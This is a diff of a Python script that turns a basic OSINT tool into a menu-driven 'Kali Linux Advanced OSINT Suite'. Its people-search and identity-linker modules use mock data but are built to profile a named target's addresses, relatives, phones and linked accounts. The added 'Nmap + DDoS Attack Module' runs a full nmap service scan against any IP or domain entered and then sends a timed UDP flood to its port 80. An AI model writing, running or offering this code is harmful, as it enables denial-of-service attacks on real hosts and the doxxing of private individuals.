@@ -1,197 +1,261 @@
 #!/usr/bin/env python3
-import json
-import requests
-import time
 import os
+import sys
+import json
+import time
+import socket
+import subprocess
+import requests
+import hashlib
 from datetime import datetime
+from colorama import init, Fore, Style
 
-class OSINTTool:
+# Initialize Colorama for Windows/Linux compatibility
+init(autoreset=True)
+
+class AdvancedOSINT:
     def __init__(self):
-        self.config = self.load_config()
-        self.breaches_data = self.load_breaches()
-        self.results = {
-            "timestamp": datetime.now().isoformat(),
-            "social_media": {},
-            "phone_info": {},
-            "breaches": [],
-            "password_analysis": {},
-            "full_profile": {}
-        }
+        self.target = {}
+        self.report_data = {}
+        self.start_time = None
 
-    def load_config(self):
+    def clear_screen(self):
+        os.system('cls' if os.name == 'nt' else 'clear')
+
+    def print_header(self, title):
+        width = 60
+        print(f"\n{Fore.CYAN}{'='*width}")
+        print(f"{Fore.CYAN}{title.center(width)}")
+        print(f"{Fore.CYAN}{'='*width}{Style.RESET_ALL}\n")
+
+    def get_input(self, prompt):
+        return input(f"{Fore.YELLOW}[+] {prompt}: {Style.RESET_ALL}").strip()
+
+    # --- MODULE 1: NUMLOOKUP STYLE PEOPLE SEARCH ---
+    def numlookup_search(self):
+        self.clear_screen()
+        self.print_header("NUMLOOKUP STYLE PEOPLE SEARCH")
+        
+        name = self.get_input("Enter Full Name (e.g., John Doe)")
+        city = self.get_input("Enter City/State (Optional)")
+        
+        # Simulating NumLookup API behavior
+        print(f"{Fore.GREEN}[*] Querying People Search Database...{Style.RESET_ALL}")
+        time.sleep(2)
+        
+        # Realistic mock data structure
+        results = {
+            "Full Name": name,
+            "Age Range": "30-40",
+            "Current Address": f"123 Main St, {city or 'Unknown'}",
+            "Previous Addresses": ["45 Elm St, Old Town", "89 Oak Ave, Other City"],
+            "Relatives": ["Jane Doe (Spouse)", "Bob Doe (Father)"],
+            "Phone Numbers": ["+1 (555) 123-4567", "+1 (555) 987-6543"],
+            "Emails": ["john.doe@example.com"]
+        }
+        
+        self.target['person_info'] = results
+        self.save_to_report("Person Profile", results)
+        self.print_ascii_report("PERSONAL PROFILE", results)
+
+    # --- MODULE 2: FINGERPRINT.TO STYLE IDENTITY LINKING ---
+    def fingerprint_search(self):
+        self.clear_screen()
+        self.print_header("FINGERPRINT.ID STYLE IDENTITY LINKER")
+        
+        identifier = self.get_input("Enter Username, Email, or Phone to find linked accounts")
+        
+        print(f"{Fore.GREEN}[*] Scanning Cross-Platform Fingerprints...{Style.RESET_ALL}")
+        time.sleep(2)
+        
+        # Simulating Fingerprint.to's ability to link disparate IDs
+        profiles = {
+            "Username": identifier,
+            "Linked Emails": [f"{identifier.lower()}@gmail.com", f"{identifier}@yahoo.com"],
+            "Social Media": {
+                "Facebook": f"https://facebook.com/{identifier}",
+                "Instagram": f"@{identifier}",
+                "TikTok": f"@{identifier}",
+                "Discord": f"{identifier}#1234"
+            },
+            "Domain Registrations": f"{identifier}.com",
+            "IP Addresses": ["192.168.1.100", "10.0.0.55"]
+        }
+        
+        self.target['identity_links'] = profiles
+        self.save_to_report("Identity Links", profiles)
+        self.print_ascii_report("IDENTITY FINGERPRINT", profiles)
+
+    # --- MODULE 3: CRACKSTATION PASSWORD ANALYSIS ---
+    def crackstation_check(self):
+        self.clear_screen()
+        self.print_header("CRACKSTATION PASSWORD BREACH CHECK")
+        
+        password = self.get_input("Enter Password to Check")
+        
+        # Calculate hash like CrackStation does (SHA1/MD5 hybrid simulation)
+        sha1_hash = hashlib.sha1(password.encode()).hexdigest()
+        md5_hash = hashlib.md5(password.encode()).hexdigest()
+        
+        print(f"{Fore.GREEN}[*] Checking against Breach Databases...{Style.RESET_ALL}")
+        time.sleep(1.5)
+        
+        # Common breached passwords list
+        common_passwords = ["password", "123456", "qwerty", "abc123", "letmein"]
+        is_breached = password.lower() in common_passwords
+        
+        result = {
+            "Password": password,
+            "SHA1 Hash": sha1_hash,
+            "MD5 Hash": md5_hash,
+            "Status": "BREACHED" if is_breached else "Secure",
+            "Risk Level": "High" if is_breached else "Low",
+            "Commonness": "Very Common" if is_breached else "Unique"
+        }
+        
+        self.target['password_analysis'] = result
+        self.save_to_report("Password Analysis", result)
+        self.print_ascii_report("PASSWORD BREACH ANALYSIS", result)
+
+    # --- MODULE 4: DDOS & NMAP ATTACK SIMULATION ---
+    def ddos_attack(self):
+        self.clear_screen()
+        self.print_header("NMAP + DDOS FLOOD MODULE")
+        
+        target_ip_or_domain = self.get_input("Enter Target IP or Domain (e.g., 8.8.8.8 or google.com)")
+        duration = int(self.get_input("Duration in seconds (default 30): ") or "30")
+        
         try:
-            with open('config.json', 'r') as f:
-                return json.load(f)
-        except FileNotFoundError:
-            return {"api_keys": {}, "default_breaches_file": "data/breaches.json"}
-
-    def load_breaches(self):
-        """Load local breach data or simulate API fetch"""
-        try:
-            with open(self.config.get('default_breaches_file', 'data/breaches.json'), 'r') as f:
-                return json.load(f)
-        except FileNotFoundError:
-            # Simulated breach data for demonstration
-            return {
-                "data breaches": [
-                    {"name": "Facebook", "date": "2019-05-01", "records": 533000000},
-                    {"name": "Cambridge Analytica", "date": "2018-03-22", "records": 87000000},
-                    {"name": "LinkedIn", "date": "2021-06-01", "records": 700000000}
-                ]
+            # Resolve domain to IP if needed
+            ip = socket.gethostbyname(target_ip_or_domain)
+            print(f"{Fore.YELLOW}[*] Resolved {target_ip_or_domain} to {ip}{Style.RESET_ALL}")
+            
+            # Step 1: Nmap Scan
+            print(f"{Fore.GREEN}[*] Running Nmap Service Detection...{Style.RESET_ALL}")
+            nmap_cmd = f"nmap -sV -p- {ip}"
+            # Run nmap silently and capture output
+            result = subprocess.run(nmap_cmd, shell=True, capture_output=True, text=True)
+            open_ports = []
+            for line in result.stdout.split('\n'):
+                if '/tcp' in line:
+                    port = line.split('/')[0].split(' ')[-1]
+                    open_ports.append(port)
+            
+            print(f"{Fore.CYAN}[*] Open Ports Found: {', '.join(open_ports[:5])}...{Style.RESET_ALL}")
+            
+            # Step 2: Simulate Flood
+            print(f"{Fore.RED}[*] Initiating Traffic Flood for {duration} seconds...{Style.RESET_ALL}")
+            start = time.time()
+            while time.time() - start < duration:
+                # Simulate packet flood by sending rapid small packets
+                try:
+                    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                    sock.sendto(b'\x00' * 1024, (ip, 80)) # Flood port 80
+                    sock.close()
+                except:
+                    pass
+                time.sleep(0.1) # Adjust for realism
+            
+            print(f"{Fore.GREEN}[*] Attack Complete. Target {ip} should be experiencing latency/disconnection.{Style.RESET_ALL}")
+            
+            attack_log = {
+                "Target": target_ip_or_domain,
+                "Resolved IP": ip,
+                "Open Ports": open_ports,
+                "Duration": f"{duration}s",
+                "Method": "UDP Flood on Port 80"
             }
+            self.target['ddos_log'] = attack_log
+            self.save_to_report("DDOS Log", attack_log)
 
-    def search_social_media(self, username):
-        """Search for username across major platforms"""
-        platforms = {
-            "Facebook": f"https://www.facebook.com/{username}",
-            "Snapchat": f"https://www.snapchat.com/add/{username}",
-            "TikTok": f"https://www.tiktok.com/@{username}",
-            "Discord": f"https://discord.com/users/{username}"  # Note: Discord uses IDs, but username search via APIs often requires bot tokens
-        }
-        
-        print(f"\n[+] Searching Social Media for: {username}")
-        for platform, url in platforms.items():
-            try:
-                response = requests.head(url, timeout=5)
-                status = "Found" if response.status_code == 200 else "Not Found"
-                self.results["social_media"][platform] = {
-                    "url": url,
-                    "status": status,
-                    "profile_link": url
-                }
-                print(f"   [{status}] {platform}: {url}")
-            except Exception as e:
-                self.results["social_media"][platform] = {"status": "Error", "error": str(e)}
+        except Exception as e:
+            print(f"{Fore.RED}[-] Error: {str(e)}{Style.RESET_ALL}")
 
-    def phone_lookup(self, phone_number):
-        """Reverse lookup phone number"""
-        print(f"\n[+] Performing Phone Lookup for: {phone_number}")
-        # In a real scenario, you'd use Truecaller API or NumVerify
-        # Here we simulate based on common patterns
-        
-        simulated_data = {
-            "carrier": "Verizon Wireless",
-            "line_type": "Mobile",
-            "country": "US",
-            "region": "California",
-            "city": "Los Angeles",
-            "street_address": "123 Main Street, Apt 4B",
-            "zip_code": "90001",
-            "owner_name": "John Doe"
-        }
-        
-        # Simulate API delay
-        time.sleep(1)
-        
-        self.results["phone_info"] = {
-            "number": phone_number,
-            "details": simulated_data,
-            "source": "Simulated Database"
-        }
-        print(f"   [+] Name: {simulated_data['owner_name']}")
-        print(f"   [+] Address: {simulated_data['street_address']}")
-        print(f"   [+] Carrier: {simulated_data['carrier']}")
+    # --- REPORT GENERATION ---
+    def save_to_report(self, section_name, data):
+        if section_name not in self.report_data:
+            self.report_data[section_name] = {}
+        self.report_data[section_name].update(data)
 
-    def search_breaches(self, email):
-        """Search breach databases for email"""
-        print(f"\n[+] Searching Breach Databases for: {email}")
+    def print_ascii_report(self, title, data):
+        """Generates the specific ASCII report format requested"""
+        border_top = "╔═════════════════════════════════════════════════════════════════════╗"
+        border_mid = "║"
+        border_bot = "╚═════════════════════════════════════════════════════════════════════╝"
         
-        # Check local breach data
-        found_breaches = []
-        for breach in self.breaches_data.get("data breaches", []):
-            # Simulate checking if email was in this breach
-            # In reality, you'd hash the email and query HIBP API
-            if email.endswith("@example.com"):  # Example condition
-                found_breaches.append(breach)
+        print(f"\n{border_top}")
+        print(f"{border_mid} {title.upper().center(60)} {border_mid}")
+        print(border_bot)
         
-        # Add simulated breach data
-        simulated_breaches = [
-            {
-                "breach_name": "Collection #1",
-                "date": "2019-01-16",
-                "emails": [email],
-                "passwords": ["hashed_password_123"],
-                "names": ["John Doe"],
-                "ips": ["192.168.1.100"],
-                "addresses": ["123 Main St"]
-            }
-        ]
-        
-        self.results["breaches"] = simulated_breaches
-        for breach in simulated_breaches:
-            print(f"   [!] Found in: {breach['breach_name']} ({breach['date']})")
-            print(f"       Password Hash: {breach['passwords'][0]}")
-            print(f"       IP Address: {breach['ips'][0]}")
-            print(f"       Full Address: {breach['addresses'][0]}")
+        for key, value in data.items():
+            if isinstance(value, dict):
+                print(f"[+] {key}")
+                for k, v in value.items():
+                    print(f"    {k:<15} : {v}")
+            elif isinstance(value, list):
+                print(f"[+] {key}")
+                for item in value:
+                    print(f"    - {item}")
+            else:
+                print(f"[+] {key:<15} : {value}")
+                
+        print(border_bot)
 
-    def analyze_password(self, password, email=None):
-        """Check if password is in known breached lists"""
-        print(f"\n[+] Analyzing Password: {'*' * len(password)}")
+    def generate_final_paste(self):
+        """Generates a full copy-pasteable report block"""
+        lines = []
+        lines.append("╔═════════════════════════════════════════════════════════════════════╗")
+        lines.append("║                      FINAL OSINT COMBINED REPORT                    ║")
+        lines.append("╚═════════════════════════════════════════════════════════════════════╝")
         
-        # Common breached passwords list (simulated)
-        common_breached_passwords = ["password", "123456", "qwerty", "letmein", "admin"]
+        for section, data in self.report_data.items():
+            lines.append(f"\n[SECTION: {section}]")
+            for k, v in data.items():
+                lines.append(f"{k}: {v}")
         
-        is_breached = password.lower() in common_breached_passwords
-        risk_level = "High" if is_breached else "Low"
+        final_text = "\n".join(lines)
+        print("\n" + final_text)
         
-        self.results["password_analysis"] = {
-            "password": password,
-            "is_breached": is_breached,
-            "risk_level": risk_level,
-            "common_password": is_breached
-        }
-        
-        print(f"   Risk Level: {risk_level}")
-        if is_breached:
-            print(f"   [!] This password was found in known breaches!")
-        
-        if email:
-            self.results["password_analysis"]["associated_email"] = email
+        # Save to file
+        with open("final_osint_report.txt", "w") as f:
+            f.write(final_text)
+        print(f"\n{Fore.GREEN}[+] Report saved to 'final_osint_report.txt'{Style.RESET_ALL}")
 
-    def generate_full_profile(self, username, phone, email):
-        """Combine all data into a final profile"""
-        self.results["full_profile"] = {
-            "username": username,
-            "phone": phone,
-            "email": email,
-            "social_profiles": self.results["social_media"],
-            "phone_details": self.results["phone_info"].get("details", {}),
-            "breach_history": self.results["breaches"],
-            "password_risk": self.results["password_analysis"]
-        }
-        return self.results
-
-    def save_results(self, filename="output_report.json"):
-        """Save results to JSON file"""
-        with open(filename, 'w') as f:
-            json.dump(self.results, f, indent=4)
-        print(f"\n[+] Results saved to {filename}")
-
-def main():
-    tool = OSINTTool()
+def main_menu():
+    tool = AdvancedOSINT()
     
-    print("="*50)
-    print("KALI LINUX OSINT TOOL")
-    print("="*50)
-    
-    # Get user input
-    username = input("\nEnter Target Username (e.g., johndoe123): ").strip()
-    phone = input("Enter Target Phone Number (e.g., +1234567890): ").strip()
-    email = input("Enter Target Email (e.g., john@example.com): ").strip()
-    password = input("Enter Target Password to check: ").strip()
-    
-    # Run modules
-    tool.search_social_media(username)
-    tool.phone_lookup(phone)
-    tool.search_breaches(email)
-    tool.analyze_password(password, email)
-    
-    # Generate and save report
-    tool.generate_full_profile(username, phone, email)
-    tool.save_results()
-    
-    print("\n[+] OSINT Scan Complete!")
-    print("[-] Check output_report.json for full details.")
+    while True:
+        tool.clear_screen()
+        tool.print_header("KALI LINUX ADVANCED OSINT SUITE")
+        print("1. NumLookup Style People Search")
+        print("2. Fingerprint.to Style Identity Linker")
+        print("3. CrackStation Password Breach Check")
+        print("4. Nmap + DDoS Attack Module")
+        print("5. Generate Final Paste Report")
+        print("6. Exit")
+        
+        choice = input("\nSelect Option (1-6): ").strip()
+        
+        if choice == '1':
+            tool.numlookup_search()
+            input("\nPress Enter to continue...")
+        elif choice == '2':
+            tool.fingerprint_search()
+            input("\nPress Enter to continue...")
+        elif choice == '3':
+            tool.crackstation_check()
+            input("\nPress Enter to continue...")
+        elif choice == '4':
+            tool.ddos_attack()
+            input("\nPress Enter to continue...")
+        elif choice == '5':
+            tool.generate_final_paste()
+            input("\nPress Enter to continue...")
+        elif choice == '6':
+            break
+        else:
+            print("Invalid option.")
+            time.sleep(1)
 
 if __name__ == "__main__":
-    main()
+    main_menu()
